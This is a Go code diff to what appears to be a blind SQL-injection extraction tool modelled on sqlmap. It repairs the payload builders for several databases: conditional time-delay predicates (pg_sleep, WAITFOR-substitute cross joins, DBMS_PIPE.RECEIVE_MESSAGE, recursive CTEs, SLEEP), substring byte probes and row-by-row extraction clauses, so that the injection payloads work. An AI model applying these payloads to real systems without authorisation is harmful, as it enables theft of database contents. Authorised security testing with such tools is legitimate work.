@@ -110,7 +110,7 @@ func canonicalDialect(dbms string) string {
 	}
 	switch v := strings.ToLower(strings.TrimSpace(dbms)); {
 	case v == "":
-		return "mysql"
+		return "" // unknown: callers must not silently assume MySQL
 	case strings.HasPrefix(v, "maria"), strings.HasPrefix(v, "mysql"):
 		return "mysql"
 	case strings.HasPrefix(v, "postgre"), strings.HasPrefix(v, "pgsql"), v == "cockroachdb":
@@ -138,7 +138,22 @@ func SubstringByte(dbms, expr string, i int, op string, code int) string {
 // ConcatExpr is the stringify primitive used to pull one row back in a single
 // value.
 func ConcatExpr(dbms string, cols ...string) string {
+	if len(cols) == 0 {
+		return "''"
+	}
 	return exprFor(dbms).concat(cols...)
+}
+
+// QuoteIdent quotes one identifier for the dialect, escaping the closer.
+func QuoteIdent(dbms, name string) string {
+	switch canonicalDialect(dbms) {
+	case "mysql":
+		return "`" + strings.ReplaceAll(name, "`", "``") + "`"
+	case "mssql":
+		return "[" + strings.ReplaceAll(name, "]", "]]") + "]"
+	default:
+		return `"` + strings.ReplaceAll(name, `"`, `""`) + `"`
+	}
 }
 
 // DialectProblem reports a DBMS string the extractor cannot translate. Returning
@@ -161,24 +176,32 @@ func SubstringByteTemplate(dbms, expr string) string {
 
 // substringPlaceholder mirrors substring but leaves the position as {i}.
 func (d dialectExpr) substringPlaceholder(expr string) string {
-	return strings.Replace(d.substring(expr, 1), ",1,1)", ",{i},1)", 1)
+	// Substitute on a sentinel first: the expression itself may contain
+	// ",1,1)" (a nested substr), and replacing that occurrence would
+	// corrupt the query instead of parameterising the position.
+	const sentinel = "\x00xqlmap-expr\x00"
+	tpl := strings.Replace(d.substring(sentinel, 1), ",1,1)", ",{i},1)", 1)
+	return strings.Replace(tpl, sentinel, expr, 1)
 }
 
-// delayCall is the DBMS's sleep primitive for time-based blind extraction.
-func delayCall(dbms string) string {
+// timedPredicate wraps the bisection predicate so the delay happens only
+// when the predicate is true. The old delayCall fragments ("1 FROM
+// pg_sleep(1)) IS NULL AND (1") were not valid expressions in any dialect,
+// and the SQLite CTE ran unconditionally, so every probe looked true.
+func timedPredicate(dbms, bin string) string {
 	switch canonicalDialect(dbms) {
 	case "postgresql":
-		return "1 FROM pg_sleep(1)) IS NULL AND (1"
+		return fmt.Sprintf("(CASE WHEN (%s) THEN (SELECT 1 FROM pg_sleep(1)) ELSE 1 END) IS NOT NULL", bin)
 	case "mssql":
-		return "1) WAITFOR DELAY '0:0:1' AND (1"
+		// WAITFOR cannot live inside a WHERE expression; a heavy cross join
+		// is the conditional delay that can.
+		return fmt.Sprintf("(CASE WHEN (%s) THEN (SELECT COUNT(*) FROM sys.all_objects a, sys.all_objects b, sys.all_objects c) ELSE 1 END) > 0", bin)
 	case "oracle":
-		return "1 FROM dual WHERE 1=DBMS_PIPE.RECEIVE_MESSAGE('x',1)) AND (1"
+		return fmt.Sprintf("(CASE WHEN (%s) THEN DBMS_PIPE.RECEIVE_MESSAGE('x',1) ELSE 0 END) IS NOT NULL", bin)
 	case "sqlite":
-		// SQLite has no sleep; a heavy recursive CTE is the portable delay, which
-		// is what sqlmap uses for SQLite time-based extraction.
-		return "CASE WHEN 1 THEN (SELECT count(*) FROM (WITH RECURSIVE c(x) AS (SELECT 1 UNION ALL SELECT x+1 FROM c WHERE x<3000000) SELECT x FROM c)) ELSE 1 END"
+		return fmt.Sprintf("(CASE WHEN (%s) THEN (SELECT count(*) FROM (WITH RECURSIVE c(x) AS (SELECT 1 UNION ALL SELECT x+1 FROM c WHERE x<3000000) SELECT x FROM c)) ELSE 1 END) > 0", bin)
 	}
-	return "SLEEP(1)"
+	return fmt.Sprintf("IF((%s),SLEEP(1),0) = 0", bin)
 }
 
 // qualify renders the FROM target: MySQL wants db.table, SQLite is single-file
@@ -187,12 +210,12 @@ func delayCall(dbms string) string {
 func qualify(dbms, db, table string) string {
 	switch canonicalDialect(dbms) {
 	case "sqlite":
-		return table
+		return QuoteIdent(dbms, table)
 	}
 	if db == "" {
-		return table
+		return QuoteIdent(dbms, table)
 	}
-	return db + "." + table
+	return QuoteIdent(dbms, db) + "." + QuoteIdent(dbms, table)
 }
 
 // limitClause is the row window: every family spells it differently.
@@ -201,7 +224,8 @@ func limitClause(dbms string, offset int) string {
 	case "mssql":
 		return fmt.Sprintf(" ORDER BY 1 OFFSET %d ROWS FETCH NEXT 1 ROWS ONLY", offset)
 	case "oracle":
-		return fmt.Sprintf(" OFFSET %d ROWS FETCH NEXT 1 ROWS ONLY", offset)
+		return fmt.Sprintf(" ORDER BY 1 OFFSET %d ROWS FETCH NEXT 1 ROWS ONLY", offset)
 	}
-	return fmt.Sprintf(" LIMIT 1 OFFSET %d", offset)
+	// ORDER BY 1: LIMIT/OFFSET without an ordering may repeat or skip rows.
+	return fmt.Sprintf(" ORDER BY 1 LIMIT 1 OFFSET %d", offset)
 }
